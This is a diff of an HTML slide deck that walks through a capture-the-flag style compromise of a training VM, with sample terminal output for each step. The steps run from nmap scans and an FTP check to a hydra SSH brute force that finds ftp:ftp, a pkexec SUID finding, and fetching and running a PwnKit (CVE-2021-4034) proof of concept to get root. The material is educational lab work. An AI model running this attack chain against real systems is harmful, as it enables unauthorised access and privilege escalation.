@@ -46,7 +46,7 @@
 
         h1 {
             font-family: var(--font-mono);
-            font-size: 2.5rem;
+            font-size: 5rem;
             color: var(--accent);
             margin: 0;
         }
@@ -78,7 +78,7 @@
 
         .step-title {
             font-family: var(--font-mono);
-            font-size: 1.8rem;
+            font-size: 4rem;
             margin: 0;
         }
 
@@ -89,7 +89,7 @@
             border-radius: 0 8px 8px 0;
             margin-bottom: 1.5rem;
             font-style: italic;
-            font-size: 1.1rem;
+            font-size: 2.0rem;
         }
 
         code {
@@ -124,6 +124,73 @@
             margin-bottom: 0.5rem;
             font-size: 0.9rem;
         }
+
+        .terminal {
+            background: var(--code-bg);
+            border-radius: 6px;
+            padding: 1rem;
+            font-family: var(--font-mono);
+            font-size: 1.15rem;
+            line-height: 1.55;
+            white-space: pre-wrap;
+            word-break: break-word;
+            margin: 0;
+        }
+
+        .terminal .prompt { color: var(--accent); }
+        .terminal .out { color: var(--text-muted); }
+        .terminal .hl { color: var(--accent); font-weight: bold; }
+        .terminal .note { color: #6ea8ff; }
+
+        .terminal .stage {
+            color: #6ea8ff;
+            font-weight: bold;
+        }
+
+        .terminal .result {
+            display: block;
+            margin-top: 0.6rem;
+            padding-top: 0.6rem;
+            border-top: 1px dashed var(--border);
+            color: var(--accent);
+            font-weight: bold;
+            font-size: 1.25rem;
+        }
+
+        .compare-table {
+            width: 100%;
+            border-collapse: collapse;
+            background: var(--code-bg);
+            border-radius: 6px;
+            overflow: hidden;
+            font-family: var(--font-mono);
+            font-size: 1rem;
+            margin: 0.8rem 0;
+        }
+
+        .compare-table th,
+        .compare-table td {
+            padding: 0.6em 0.8em;
+            text-align: left;
+            border-bottom: 1px solid var(--border);
+        }
+
+        .compare-table th {
+            color: #6ea8ff;
+            font-weight: bold;
+        }
+
+        .compare-table td:first-child {
+            color: var(--text-muted);
+            white-space: nowrap;
+        }
+
+        .compare-table tr:last-child th,
+        .compare-table tr:last-child td {
+            border-bottom: none;
+        }
+
+        .compare-table .hl { color: var(--accent); font-weight: bold; }
 
         /* ---------- flip card ---------- */
         .flip-card {
@@ -190,7 +257,7 @@
         .flip-card-back .flip-hint { margin-top: 1rem; padding-top: 0; }
 
         .explanation {
-            font-size: 1rem;
+            font-size: 1.5rem;
             color: var(--text-muted);
             margin: 0;
         }
@@ -435,7 +502,7 @@
     <header class="slide">
         <h1>Recon to Root</h1>
         <p class="subtitle">A Chronological Narrative of the <code>local</code> Audit</p>
-        <p class="subtitle" style="font-size: 0.85rem; margin-top: 1rem;">tap a command card for the detailed explanation</p>
+        
     </header>
 
     <!-- STEP 1 -->
@@ -452,10 +519,17 @@
                 <div class="flip-card-front">
                     <span class="comment"># Checking the digital fingerprint (SHA1) of the VM image</span>
                     <code>sha1sum ~/Downloads/01-Local1.utm.zip</code>
+                    <pre class="terminal"><span class="prompt">$</span> sha1sum ~/Downloads/01-Local1.utm.zip
+<span class="hl">d4a40ca50044778ddc01a57ac16382e4140000e0</span>  <span class="out">01-Local1.utm.zip</span>
+
+<span class="out">published hash (from the VM release page):</span>
+<span class="hl">d4a40ca50044778ddc01a57ac16382e4140000e0</span>
+
+<span class="result">✓ hashes match → file is authentic</span></pre>
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> We download the official VM image, which is published alongside a unique <strong class="kw">SHA1 fingerprint</strong>. Running <code>sha1sum</code> locally recomputes that same fingerprint from our copy of the file. If our hash <strong class="kw">matches</strong> the published one character-for-character, we've proven the file is <strong class="kw">authentic and untampered</strong> — not corrupted in transit, not swapped for a malicious lookalike. Any <strong class="kw">mismatch</strong> means the file can't be trusted, before a single test is run against it.</p>
+                    <p class="explanation"><strong>What's happening?</strong> Think of this like a wax seal on a letter. Whoever made the VM published a unique <strong class="kw">fingerprint</strong> for the exact file they created. We run one command to generate our own fingerprint from the copy we downloaded. If the two fingerprints <strong class="kw">match</strong> exactly, we know nobody <strong class="kw">tampered</strong> with or damaged the file on its way to us. If they <strong class="kw">don't match</strong>, we stop right there — better to find out now than test something we can't trust.</p>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
@@ -473,14 +547,30 @@
         </div>
         <div class="flip-card" tabindex="0" role="button" aria-pressed="false">
             <div class="flip-card-inner">
-                <div class="flip-card-front"so >
+                <div class="flip-card-front">
                     <span class="comment"># Scanning the local network for all active devices</span>
-                    <code>nmap -sn 10.106.3.0/24</code>
+                    <code>sudo nmap -sn -e $IFACE 10.106.3.0/24</code>
+                    <pre class="terminal"><span class="stage">① find our own subnet</span>
+<span class="prompt">$</span> ifconfig $IFACE
+en0: <span class="out">ether e2:4b:22:5c:d2:03</span>
+     inet <span class="hl">10.106.3.42</span> netmask <span class="hl">0xffffff00</span> broadcast 10.106.3.255
+     <span class="out">status: active</span>
+     <span class="out">→ 255.255.255.0 = /24 → subnet 10.106.3.0/24</span>
+
+<span class="stage">② find the VM's MAC</span>  <span class="out">(read straight from config.plist, not the GUI)</span>
+<span class="prompt">$</span> grep -A1 MacAddress 01-Local1.utm/config.plist
+MAC Address: <span class="hl">B2:30:ED:D9:C7:D5</span></pre>
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> This is one sweep, run once the VM is already booted — not a "scan before / scan after and diff" trick. A before-boot scan wouldn't help anyway: the VM isn't on the network yet, so it can't show up in it. On a real shared network with 40+ other live devices constantly sleeping, waking, joining and leaving, a before/after diff gets fooled — someone else's laptop reconnecting looks identical to "a new host appeared."</p>
-                    <p class="explanation" style="margin-top: 1rem;">So instead: <code>nmap -sn</code> probes every address in the /24 and lists whoever answers, MAC address included — no port scan yet, just "who's home." We already know the VM's <strong>MAC address</strong> (B2:30:ED...) ahead of time, fixed in its network adapter config, and it never changes across reboots or DHCP leases — unlike its IP. We filter that one list for the host whose MAC matches, which tells us <em>only</em> its current IP (<code>10.106.3.28</code>) — nothing about ports. Finding out what's actually open on that IP is a separate job, done next.</p>
+                    <span class="comment"># Scanning the local network for all active devices</span>
+                    <code>sudo nmap -sn -e $IFACE 10.106.3.0/24</code>
+                    <pre class="terminal"><span class="stage">③ sweep the subnet — retries automatically</span>  <span class="out">(campus wifi is busy; one pass can miss it)</span>
+<span class="prompt">$</span> sudo nmap -sn -e $IFACE 10.106.3.0/24  <span class="out">(attempt 1/12 ... no match)</span>
+<span class="prompt">$</span> sudo nmap -sn -e $IFACE 10.106.3.0/24  <span class="out">(attempt 2/12)</span>
+Nmap scan report for <span class="hl">10.106.3.28</span>
+MAC Address: <span class="hl">B2:30:ED:D9:C7:D5</span> <span class="out">(Unknown)</span>
+<span class="result">✓ found on attempt 2/12 → target = 10.106.3.28</span></pre>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
@@ -491,7 +581,7 @@
     <div class="step slide">
         <div class="step-header">
             <span class="step-num">03</span>
-            <h2 class="step-title">Mapping the Surface</h2>
+            <h2 class="step-title">ATTACK Surface</h2>
         </div>
         <div class="narrative">
             "Now that we have the address, we need to see which doors are open. We're looking for services like web servers or file transfers that might have a weakness."
@@ -500,11 +590,18 @@
             <div class="flip-card-inner">
                 <div class="flip-card-front">
                     <span class="comment"># Identifying all open ports and the software versions running on them</span>
-                    <code>nmap -sV -p- 10.106.3.28</code>
+                    <code>sudo nmap -sV -p- -e $IFACE 10.106.3.28</code>
+                    <pre class="terminal"><span class="out">Not shown: 65533 closed tcp ports (reset)</span>
+PORT   STATE SERVICE VERSION
+<span class="hl">21/tcp open  ftp     ProFTPD</span>
+<span class="hl">22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu</span>
+
+<span class="result">✓ 2 doors open — no web server (80) found</span></pre>
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> <code>-sV</code> fingerprints the service and version banner behind each open port, and <code>-p-</code> scans the full 65535-port range instead of just the common 1000, so nothing hides on a non-standard port. Three doors open: <strong>FTP</strong> (21), <strong>SSH</strong> (22), and <strong>Web</strong> (80). Each is a distinct attack surface, so each gets investigated on its own merits before we commit time to any one of them.</p>
+                    <p class="explanation"><strong>What's happening?</strong> Every open port is like an <strong class="kw">unlocked door</strong> on a house. This scan knocks on every single door — <strong class="kw">all 65,535</strong> of them, not just the usual ones — and asks whoever answers "who are you, and what version are you running?" That way nothing can hide behind an unusual door number.</p>
+                    <p class="explanation" style="margin-top: 1rem;">Only <strong class="kw">two doors</strong> turned out to be unlocked: file transfer (<strong class="kw">FTP</strong>) and remote login (<strong class="kw">SSH</strong>). No website is running — <strong class="kw">port 80 never answers</strong> — even though a stray webpage file later turns up sitting inside the FTP folder, a clue rather than a door. Each unlocked door gets checked on its own before we commit time to any one of them.</p>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
@@ -515,7 +612,7 @@
     <div class="step slide">
         <div class="step-header">
             <span class="step-num">04</span>
-            <h2 class="step-title">The First Lead (and a Dead End)</h2>
+            <h2 class="step-title">The First Lead (Dead End)</h2>
         </div>
         <div class="narrative">
             "The FTP server allows anyone to log in without a password. It looks like a huge hole, but as auditors, we don't assume—we verify."
@@ -525,10 +622,22 @@
                 <div class="flip-card-front">
                     <span class="comment"># Checking if the server supports a specific file-copy exploit (mod_copy)</span>
                     <code>curl -v -Q "SITE HELP" ftp://10.106.3.28/</code>
+                    <pre class="terminal">&lt; 220 ProFTPD Server (ProFTPD Default Installation)
+&gt; USER anonymous
+&lt; 331 Anonymous login ok, send your complete email address as your password
+&gt; PASS ftp@example.com
+&lt; 230 Anonymous access granted, restrictions apply
+&gt; SITE HELP
+&lt; 214-The following SITE commands are recognized (* =&gt;'s unimplemented)
+<span class="out">&lt;  HELP</span>
+<span class="out">&lt;  CHGRP</span>
+<span class="out">&lt;  CHMOD</span>
+&lt; 214 Direct comments to root@ubuntu
+<span class="result">✗ no CPFR/CPTO → mod_copy not available, dead end confirmed</span></pre>
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> Anonymous FTP looks like a gift, but a professional audit verifies rather than assumes. <code>SITE HELP</code> asks the server to list its custom SITE subcommands. Since <code>CPFR</code>/<code>CPTO</code> (the ProFTPD mod_copy commands behind CVE-2015-3306) aren't in that list, the unauthenticated file-copy exploit isn't available here — ruled out in one request instead of burning time on a path that was never open.</p>
+                    <p class="explanation"><strong>What's happening?</strong> Anyone can log into this FTP server <strong class="kw">without a password</strong> — that already sounds bad. But before getting excited, we check for one specific <strong class="kw">known bug</strong> that would let a random visitor copy files around the server without permission. We ask the server to list its special commands, and the two commands that bug needs simply <strong class="kw">aren't there</strong>. So that particular shortcut is <strong class="kw">closed</strong> — not because we assumed so, but because we checked and got a clear answer.</p>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
@@ -549,10 +658,28 @@
                 <div class="flip-card-front">
                     <span class="comment"># Trying a targeted list of usernames and passwords against SSH</span>
                     <code>hydra -L users.txt -P passwords.txt ssh://10.106.3.28</code>
+                    <pre class="terminal"><span class="stage">users.txt</span>
+ftp
+root
+admin
+
+<span class="stage">passwords.txt</span>
+ftp
+ftp123
+admin
+password
+
+<span class="prompt">$</span> hydra -L users.txt -P passwords.txt ssh://10.106.3.28
+<span class="out">[DATA] 12 login tries (l:3/p:4), ~3 tries per task</span>
+<span class="out">[DATA] attacking ssh://10.106.3.28:22/</span>
+[22][ssh] host: 10.106.3.28   login: <span class="hl">ftp</span>   password: <span class="hl">ftp</span>
+<span class="out">1 of 1 target successfully completed, 1 valid password found</span>
+
+<span class="result">✓ ftp:ftp → foothold gained</span></pre>
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> With mod_copy ruled out, SSH becomes the next lead. Rather than a mass wordlist, the username and password lists are small and built from what recon already surfaced — so the brute force finishes in seconds, not hours. It lands on <code>ftp:ftp</code>, a weak credential that gets us a standard, unprivileged shell on the target.</p>
+                    <p class="explanation"><strong>What's happening?</strong> Instead of guessing thousands of random passwords, we try a short, smart list built from what we already noticed — like the word "ftp" showing up everywhere. <strong class="kw">Within seconds</strong>, one combination works: username <code>ftp</code>, password <code>ftp</code>. That's a classic case of someone <strong class="kw">reusing a service's own name as its password</strong> — and it's enough to get us a normal, <strong class="kw">low-privilege login</strong> on the machine.</p>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
@@ -573,10 +700,27 @@
                 <div class="flip-card-front">
                     <span class="comment"># Searching the entire system for "SUID" binaries (programs that run as root)</span>
                     <code>find / -perm -4000 -type f 2>/dev/null</code>
+                    <pre class="terminal"><span class="prompt">$</span> sudo -l
+<span class="out">sudo: no tty present and no askpass program specified</span>
+
+<span class="prompt">$</span> find / -perm -4000 -type f 2>/dev/null
+<span class="out">/bin/su
+/bin/mount
+/bin/umount
+/usr/bin/passwd
+/usr/bin/chsh
+/usr/bin/sudo</span>
+<span class="hl">/usr/bin/pkexec</span>
+<span class="out">/usr/lib/openssh/ssh-keysign</span>
+
+<span class="prompt">$</span> pkexec --version
+pkexec version <span class="hl">0.105</span>
+
+<span class="result">✓ pkexec 0.105 → vulnerable to CVE-2021-4034 (PwnKit)</span></pre>
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> <code>sudo -l</code> comes back empty — no easy privilege path. So instead we search the whole filesystem for SUID binaries: programs that run with the file owner's privileges (root, from permission bit 4000) regardless of who executes them. <code>2>/dev/null</code> hides the inevitable "permission denied" noise. One binary stands out, <code>/usr/bin/pkexec</code> — its version predates the fix for CVE-2021-4034, better known as <strong>PwnKit</strong>.</p>
+                    <p class="explanation"><strong>What's happening?</strong> First we ask, "am I allowed to act like an administrator?" — the answer is <strong class="kw">no</strong>. So instead we look for programs that are <strong class="kw">always allowed to act like an administrator</strong>, no matter who runs them; that's what this special permission bit means. One of those programs is called <code>pkexec</code>, and checking its version number tells us it's old enough to have a known, <strong class="kw">unpatched security hole</strong> — the one nicknamed <strong class="kw">PwnKit</strong>.</p>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
@@ -595,12 +739,25 @@
         <div class="flip-card" tabindex="0" role="button" aria-pressed="false">
             <div class="flip-card-inner">
                 <div class="flip-card-front">
-                    <span class="comment"># Compiling and running the exploit (PoC) for CVE-2021-4034</span>
-                    <code>gcc poc.c -o poc && ./poc</code>
+                    <span class="comment"># Fetching, compiling and running the exploit (PoC) for CVE-2021-4034</span>
+                    <code>curl -o poc.c &lt;poc-url&gt; && gcc poc.c -o poc && ./poc</code>
+                    <pre class="terminal"><span class="prompt">$</span> curl -s -o poc.c &lt;poc-url&gt; &amp;&amp; gcc poc.c -o poc
+
+<span class="stage">stdin (piped into ./poc)</span>
+id
+cat /root/root.txt
+exit
+
+<span class="stage">stdout</span>
+<span class="out">uid=1001(ftp) gid=1001(ftp) groups=1001(ftp)</span>
+...
+<span class="hl">uid=0(root) gid=0(root) groups=0(root),1001(ftp)</span>
+
+<span class="result">✓ ftp (1001) → root (0) — PwnKit succeeded</span></pre>
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> PwnKit abuses how pkexec handles a missing <code>argv[0]</code>: it falls through to reading environment variables it should have sanitized, letting an attacker inject a malicious shared library path that gets loaded with root privileges. The PoC crafts exactly that condition, compiles, and runs — the prompt flips from <code>$</code> to <code>#</code>, and <code>whoami</code> answers <strong>root</strong>. Full compromise, from an anonymous FTP login to root, in seven verified steps.</p>
+                    <p class="explanation"><strong>What's happening?</strong> PwnKit works because <code>pkexec</code> doesn't check itself properly when it's started in an unusual way — it ends up <strong class="kw">trusting information it should never trust</strong>, which lets us sneak in our own code disguised as something safe. We download a ready-made program that does exactly this, compile it, and run it. There's no dramatic prompt flipping from <code>$</code> to <code>#</code> like in the movies — the giveaway is quieter: one line says we're <code>ftp</code>, the very next line says we're <strong class="kw"><code>root</code></strong>. That's <strong class="kw">the entire hack, compressed into one command</strong>.</p>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
@@ -621,10 +778,46 @@
                 <div class="flip-card-front">
                     <span class="comment"># Reading the secret flag file</span>
                     <code>cat /root/root.txt</code>
+                    <img src="flag_redacted.png" alt="Terminal output of cat /root/root.txt showing an ASCII banner and a redacted flag line" style="width: 100%; border-radius: 6px; margin-top: 0.8rem; border: 1px solid var(--border);" />
                     <span class="flip-hint">tap for details</span>
                 </div>
                 <div class="flip-card-back">
-                    <p class="explanation"><strong>What's happening?</strong> <code>/root/root.txt</code> is readable only by root, so there's no ambiguity about whether the escalation actually worked. Being able to <code>cat</code> it is the audit's proof-of-impact: not "we believe this is exploitable" but "here is the file only root can read, and we read it." That's the artifact you hand back to whoever owns the box, alongside the fix: patch pkexec, and don't rely on weak credentials as a safety net.</p>
+                    <p class="explanation"><strong>What's happening?</strong> Only the <strong class="kw">administrator account</strong> is allowed to read this one file. So if we can open it, that's <strong class="kw">undeniable proof</strong> the break-in actually worked — not just "this looks exploitable on paper." On this machine, reading it prints a fun ASCII banner and a secret code (blanked out here on purpose, so this deck doesn't hand the answer to anyone else still working through the same 01Founders challenge). This file is the <strong class="kw">trophy</strong> you hand back to whoever owns the machine, along with the fix: update <code>pkexec</code>, and don't leave easy-to-guess passwords lying around.</p>
+                    <span class="flip-hint">back to command</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- BONUS: General Lesson -->
+    <div class="step slide">
+        <div class="step-header">
+            <span class="step-num">★</span>
+            <h2 class="step-title">Root, Again</h2>
+        </div>
+        <div class="narrative">
+            "PwnKit didn't need a clever new bug — pkexec already had root, all day, for everyone. That same shape shows up far outside this VM, including in how we choose our own tools."
+        </div>
+        <div class="flip-card" tabindex="0" role="button" aria-pressed="false">
+            <div class="flip-card-inner">
+                <div class="flip-card-front">
+                    <span class="comment"># Same question, asked of our own container tooling</span>
+                    <code>docker vs podman: who's running as root?</code>
+                    <table class="compare-table">
+                        <thead>
+                            <tr><th></th><th>Docker</th><th>Podman</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td>architecture</td><td>long-running root daemon</td><td>daemonless, one process/container</td></tr>
+                            <tr><td>default user</td><td class="hl">root (daemon-owned)</td><td class="hl">rootless (your own user)</td></tr>
+                            <tr><td>leaked API</td><td>root-equivalent access</td><td>no standing daemon to leak</td></tr>
+                        </tbody>
+                    </table>
+                    <pre class="terminal"><span class="result">✓ same lesson as PwnKit: don't give a process standing root it doesn't need</span></pre>
+                    <span class="flip-hint">tap for details</span>
+                </div>
+                <div class="flip-card-back">
+                    <p class="explanation"><strong>What's happening?</strong> This whole audit came down to one idea: something was <strong class="kw">quietly trusted to act as root</strong>, and that trust got abused. Docker's classic setup has the same shape — a background daemon that <strong class="kw">runs as root</strong> and does whatever any client asks it to; if that daemon (or its socket) ever leaks, it's root, no exploit required. Podman removes that <strong class="kw">permanently-root background process</strong> entirely, so there's no equivalent standing-root component to abuse in the first place. Same lesson as PwnKit — just applied to how we build things, instead of how we broke into one.</p>
                     <span class="flip-hint">back to command</span>
                 </div>
             </div>
